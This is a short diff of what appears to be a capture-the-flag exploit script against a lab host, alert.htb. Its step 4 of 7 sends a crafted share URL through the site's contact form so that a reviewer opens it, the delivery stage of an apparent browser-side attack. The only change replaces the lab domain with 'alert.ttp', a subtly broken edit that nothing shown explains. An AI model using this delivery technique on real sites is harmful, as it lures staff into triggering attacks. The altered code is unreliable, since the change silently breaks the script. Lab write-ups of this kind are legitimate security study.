@@ -98,7 +98,7 @@ assert "messages.php" in shared and "browser-proof" in shared
 print("[4/7] Submit the share URL through the real Contact workflow")
 data = urllib.parse.urlencode({
     "email": "reviewer@example.com",
-    "message": "Please review http://alert.htb" + share,
+    "message": "Please review http://alert.ttp" + share,
 }).encode()
 _, contact_confirmation = send("/contact.php", data, {"Content-Type": "application/x-www-form-urlencoded"})
 assert "Message received." in contact_confirmation, "Contact form hid successful submission feedback"
